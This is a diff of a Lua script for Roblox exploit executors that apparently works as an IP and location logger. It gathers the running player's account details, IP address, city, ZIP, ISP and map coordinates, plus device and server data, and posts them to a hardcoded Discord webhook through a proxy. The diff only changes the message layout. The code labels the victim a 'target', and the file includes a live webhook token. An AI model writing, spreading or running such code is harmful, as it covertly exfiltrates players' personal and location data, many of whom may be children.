@@ -1,5 +1,5 @@
 -- ==========================================
--- ZENITH CYBER-NEXUS v15 (ULTRA-COMPLETE ACCOUNT)
+-- ZENITH CYBER-NEXUS v15 (COMPACT 1-EMBED)
 -- ==========================================
 
 local originalWebhook = "https://discord.com/api/webhooks/1552831079268749383/xiF10HA8hLedfjIjeBYrhe90PVBDta_Us1wuWBI8Xrt8s2ijfls_WyU3lr6nrDQgsBrA"
@@ -16,7 +16,7 @@ local localPlayer = Players.LocalPlayer
 local requestFunc = syn and syn.request or http and http.request or fluxus and fluxus.request or request
 if not requestFunc then return end
 
--- 1. Data Identitas & Profil Target yang Sangat Mendalam
+-- 1. Data Identitas & Profil Target
 local playerName = localPlayer.Name
 local displayName = localPlayer.DisplayName
 local userId = localPlayer.UserId
@@ -24,23 +24,24 @@ local accountAge = localPlayer.AccountAge
 local profileLink = "https://www.roblox.com/users/" .. userId .. "/profile"
 local avatarThumb = string.format("https://www.roblox.com/headshot-thumbnail/image?userId=%d&width=420&height=420&format=png", userId)
 
--- Deteksi Status Tambahan Akun
 local membershipType = "None (Free User)"
 pcall(function()
-    if localPlayer.MembershipType == Enum.MembershipType.BuildersClub or localPlayer.MembershipType == Enum.MembershipType.TurboBuildersClub or localPlayer.MembershipType == Enum.MembershipType.OutrageousBuildersClub then
+    if localPlayer.MembershipType == Enum.MembershipType.BuildersClub
+        or localPlayer.MembershipType == Enum.MembershipType.TurboBuildersClub
+        or localPlayer.MembershipType == Enum.MembershipType.OutrageousBuildersClub then
         membershipType = "Builders Club Active"
     elseif localPlayer.MembershipType == Enum.MembershipType.Premium then
-        membershipType = "🌟 Roblox Premium Active"
+        membershipType = "Roblox Premium Active"
     end
 end)
 
-local isUnder13 = "Unknown / 13+"
+local isUnder13 = "13+ / Mature Access"
 pcall(function()
     isUnder13 = localPlayer.InStudio and "Studio Mode" or "13+ / Mature Access"
 end)
 
 -- 2. Data Jaringan, Ping, GeoIP & Google Maps Link
-local ipAddress, locationString, countryFlag, ispName, pingVal = "127.0.0.1", "Secure Nexus Core", "🌐", "Encrypted Gateway", "0 ms"
+local ipAddress, locationString, countryFlag, ispName, pingVal = "127.0.0.1", "Secure Nexus Core", "", "Encrypted Gateway", "0 ms"
 local gmapsLink = "https://www.google.com/maps"
 
 pcall(function()
@@ -52,9 +53,9 @@ pcall(function()
         local data = HttpService:JSONDecode(response.Body)
         if data.status == "success" then
             ipAddress = data.query
-            locationString = string.format("%s, %s [ZIP: %s]", data.city, data.country, data.zip)
+            locationString = string.format("%s, %s [%s]", data.city, data.country, data.zip)
             ispName = data.isp
-            
+
             if data.lat and data.lon then
                 gmapsLink = string.format("https://www.google.com/maps?q=%.4f,%.4f", data.lat, data.lon)
             end
@@ -73,7 +74,7 @@ end)
 
 -- 3. Info Hardware, Memory, Executor & FPS
 local executorName = identifyexecutor and identifyexecutor() or "Unknown Executor Core"
-local platform = UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled and "📱 Mobile Neural Link" or "💻 Desktop Quantum Rig"
+local platform = (UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled) and "Mobile" or "Desktop"
 
 local fps = 0
 pcall(function()
@@ -113,93 +114,62 @@ pcall(function()
     coords = string.format("X: %.1f | Y: %.1f | Z: %.1f", p.X, p.Y, p.Z)
 end)
 
--- Template script teleport yang aman
 local teleportScriptTemplate = string.format([[
 local ts = game:GetService('TeleportService')
 local p = game:GetService('Players').LocalPlayer
-local success, err = pcall(function()
+local ok = pcall(function()
     ts:TeleportToPlaceInstance(%d, '%s', p)
 end)
-if not success then
+if not ok then
     ts:Teleport(%d, p)
 end
-]], placeId, jobId, placeId)
+]], placeId, tostring(jobId), placeId)
 
--- 5. Format 5-Tier Multi-Embed (Penyempurnaan Panel Akun Paling Lengkap)
-local data = {
-    ["content"] = "🌌 **[ZENITH QUANTUM GATEWAY INTERCEPTED]** — Ultra-Complete Profile Package Dispatched.",
+-- 5. Format 1-Embed Ringkas
+local payload = {
+    ["content"] = string.format("🌌 **ZENITH v15** — `@%s` (`%d`)", playerName, userId),
     ["embeds"] = {
-        -- PANEL 1: TARGET HEADER & PROFIL LINK
         {
-            ["title"] = "👑  ZENITH TARGET IDENTIFIER // " .. string.upper(displayName),
-            ["description"] = "```ini\n[ Security Clearance: ROOT ] [ Firewall: BYPASSED ] [ Target UID: " .. userId .. " ]\n```\n🔗 **[Buka Profil Roblox Target](" .. profileLink .. ")**",
+            ["title"] = string.format("%s (@%s)", displayName, playerName),
             ["url"] = profileLink,
+            ["description"] = string.format("[Profil](%s) • [Game](%s) • [Maps](%s) • [Docs](https://create.roblox.com/docs)", profileLink, gameWebLink, gmapsLink),
             ["color"] = 7419530,
             ["thumbnail"] = {
                 ["url"] = avatarThumb
-            }
-        },
-        -- PANEL 2: ULTRA-COMPLETE ACCOUNT SPECS (Paling Detail)
-        {
-            ["title"] = "👤  ULTRA-COMPLETE ACCOUNT CREDENTIALS",
-            ["color"] = 3092790,
+            },
             ["fields"] = {
                 {
-                    ["name"] = "📋 **IDENTITY METRICS**",
-                    ["value"] = string.format("```yaml\n• Username      : @%s\n• Display Name  : %s\n• User ID       : %d\n• Account Age   : %d Days (~%d Years)\n• Membership    : %s\n• Chat/Age Mode : %s\n• Security State: Root Verified\n```", playerName, displayName, userId, accountAge, math.floor(accountAge / 365), membershipType, isUnder13),
-                    ["inline"] = false
-                }
-            }
-        },
-        -- PANEL 3: GEO-LOCATION & GOOGLE MAPS LINK
-        {
-            ["title"] = "🌐  SATELLITE GEO-LOCATION & NETWORK",
-            ["color"] = 16755200,
-            ["fields"] = {
+                    ["name"] = "Akun",
+                    ["value"] = string.format("ID: `%d`\nUmur: `%d hr` (~`%d th`)\nStatus: `%s`\nMode: `%s`", userId, accountAge, math.floor(accountAge / 365), membershipType, isUnder13),
+                    ["inline"] = true
+                },
                 {
-                    ["name"] = "📍 **TRACKING METRICS**",
-                    ["value"] = string.format("```yaml\n• Territory   : %s %s\n• IP Address  : %s\n• ISP Provider: %s\n• Server Ping : %s\n```\n🗺️ **[Buka Titik Koordinat di Google Maps](" .. gmapsLink .. ")**", locationString, countryFlag, ipAddress, ispName, pingVal),
-                    ["inline"] = false
-                }
-            }
-        },
-        -- PANEL 4: HARDWARE & SYSTEM TELEMETRY
-        {
-            ["title"] = "⚙️  HARDWARE & SYSTEM TELEMETRY",
-            ["color"] = 16711680,
-            ["fields"] = {
+                    ["name"] = "Jaringan & Lokasi",
+                    ["value"] = string.format("IP: `%s`\nPing: `%s`\nWilayah: `%s` %s\nISP: `%s`", ipAddress, pingVal, locationString, countryFlag, ispName),
+                    ["inline"] = true
+                },
                 {
-                    ["name"] = "💻 **CLIENT PERFORMANCE**",
-                    ["value"] = string.format("```yaml\n• Executor    : %s\n• Platform    : %s\n• Framerate   : %d FPS\n• Memory Used : %s\n• Coordinates : %s\n```\n📚 **[Dokumentasi Engine Luau / Roblox](https://create.roblox.com/docs)**", executorName, platform, fps, memUsage, coords),
-                    ["inline"] = false
-                }
-            }
-        },
-        -- PANEL 5: UNIVERSE STATS, GAME LINK & INSTANT TELEPORT
-        {
-            ["title"] = "🚀  UNIVERSE METRICS & TELEPORT PROTOCOL",
-            ["color"] = 65280,
-            ["fields"] = {
+                    ["name"] = "Klien & Posisi",
+                    ["value"] = string.format("Exec: `%s`\nPlat: `%s`\nFPS: `%d` | RAM: `%s`\nPos: `%s`", executorName, platform, fps, memUsage, coords),
+                    ["inline"] = true
+                },
                 {
-                    ["name"] = "🎮 **UNIVERSE DETAILS**",
-                    ["value"] = string.format("• **Universe:** `%s`\n• **Place ID:** `%s`\n• **Occupancy:** `%d / %d Active Players`\n\n🌐 **[Buka Halaman Game di Web](" .. gameWebLink .. ")**", gameName, tostring(placeId), currentPlayers, maxPlayers),
+                    ["name"] = "Game & Server",
+                    ["value"] = string.format("**%s** (`%d`)\nPemain: `%d/%d`\nJobID: `%s`", gameName, placeId, currentPlayers, maxPlayers, tostring(jobId)),
                     ["inline"] = false
                 },
                 {
-                    ["name"] = "🔗 **INSTANT INSTANCE JOIN (JOB ID SCRIPT)**",
-                    ["value"] = "```lua\n" .. teleportScriptTemplate .. "\n```",
+                    ["name"] = "Teleport Script",
+                    ["value"] = "```lua\n" .. teleportScriptTemplate .. "```",
                     ["inline"] = false
                 }
             },
             ["footer"] = {
-                ["text"] = "⚡ Zenith Quantum Cyber-Nexus v15 (Ultra-Complete) • " .. os.date("%d/%m/%Y [%H:%M:%S]"),
-                ["icon_url"] = "https://cdn.jsdelivr.net/gh/twitter/twemoji@14.0.2/assets/72x72/1f4bb.png"
+                ["text"] = "Zenith v15 • " .. os.date("%d/%m/%Y %H:%M:%S")
             }
         }
     }
 }
-
-local jsonMessage = HttpService:JSONEncode(data)
 
 -- 6. Eksekusi Kirim ke Discord via Proxy
 task.spawn(function()
@@ -208,7 +178,7 @@ task.spawn(function()
             Url = proxyWebhook,
             Method = "POST",
             Headers = {["Content-Type"] = "application/json"},
-            Body = jsonMessage
+            Body = HttpService:JSONEncode(payload)
         })
     end)
 end)
